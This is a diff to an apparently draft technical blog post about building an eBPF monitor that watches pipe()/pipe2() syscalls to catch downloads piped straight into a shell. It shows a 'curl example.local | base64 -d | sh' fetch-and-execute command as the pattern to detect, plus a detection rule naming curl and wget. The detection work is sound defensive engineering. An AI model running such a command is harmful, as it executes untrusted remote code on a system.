@@ -21,31 +21,9 @@ $ curl example.local | base64 -d | sh
 ```
 
 While this is an easy command to run and interpret as a user, connecting the two sides of the pipe
-is actually surprisingly complex. I've already covered how those redirections work in [The Linux Terminal](/linux-overview/terminal), and we know
-the [filesystem doesn't have a persistent pipe concept](/linux-overview/linux-filesystem), so we have to monitor the `pipe()` or `pipe2()` syscalls.
-
-## eBPF Pipemon
-
-In order to write the pipe monitor, we first need to identify how we want to build our final detection. Something like:
-
-```py
-(src.startswith("curl") || src.startswith("wget")) &&
-dst.endswith("sh")
-```
-
-This means we need to identify the name of both the `src` process (the pipe writer) and the `dst` process (the pipe reader).
-For every process, the name can be extracted from the [/proc/$PID/comm](https://www.man7.org/linux/man-pages/man5/proc_pid_comm.5.html)
-or [/proc/$PID/exe](https://www.man7.org/linux/man-pages/man5/proc_pid_exe.5.html) values. The direction, on the other hand, needs to be
-interpreted from which standard file descriptor (STDIN or STDOUT) has the pipe file descriptor.
-
-We also can't just look at every process's
-file descriptors and look for a pipe reference, as that would be too much load on the system, so we need to 
-<TO BE CONTINUED>
-
-Now we know we need:
-
-* The process name via `/proc/$PID/comm` or `/proc/$PID$/exe`
-* The process's standard file descriptors
+is actually surprisingly complex. I've already covered how those redirections work in [The Linux Terminal](/linux-overview/terminal),
+and we know the [filesystem doesn't have a persistent pipe concept](/linux-overview/linux-filesystem),
+so we have to monitor some syscalls and collect some process metadata to stitch everything together.
 
 ## Pipes In The Wild
 
@@ -67,7 +45,35 @@ Anytime malware uses shell redirects or direct piping to a shell, we know an unn
     [second](https://www.zscaler.com/blogs/cybersecurity-best-practices/frankenstein-was-a-hack-the-copy-paste-cryptominer)
 * At a lower level, [Trend Micro has documented](https://www.trendmicro.com/en_us/research/22/c/cyclops-blink-sets-sights-on-asus-routers--.html) some malware called Cyclops Blink explicitly calling the `pipe()` glibc function when targeting Asus routers
 
-## 
+## eBPF Pipemon
+
+In order to write the pipe monitor, we first need to identify how we want to build our final detection. Something like:
+
+```py
+(src.startswith("curl") || src.startswith("wget")) &&
+dst.endswith("sh")
+```
+
+This means we need to identify the name of both the `src` process (the pipe writer) and the `dst` process (the pipe reader).
+
+For every process, the PID should be tracked so we can gather additional metadata in userspace,
+and the name can be extracted from [/proc/$PID/comm](https://www.man7.org/linux/man-pages/man5/proc_pid_comm.5.html)
+or [/proc/$PID/exe](https://www.man7.org/linux/man-pages/man5/proc_pid_exe.5.html).
+The direction, on the other hand, needs to be interpreted from the standard file descriptors (STDIN or STDOUT).
+
+We also can't just look at every process's file descriptors and look for a pipe reference,
+as that would be too much load on the system; we need to first look for a pipe being created and then monitor who uses it later.
+Pipes get created with either the `pipe()` or `pipe2()` syscalls - they are very similar except the latter allows
+for some additional control via parameter flags. We don't really care about the type of pipe right now, so we can treat them equally.
+
+<!-- <TO BE CONTINUED> -->
+
+Now we know we need:
+
+* The process PID
+* The process name via `/proc/$PID/comm` or `/proc/$PID$/exe`
+* The process's standard file descriptors
+* The process creating the pipe via `pipe()` and `pipe2()` syscalls
 
 ## MITRE ATT&CK References
 
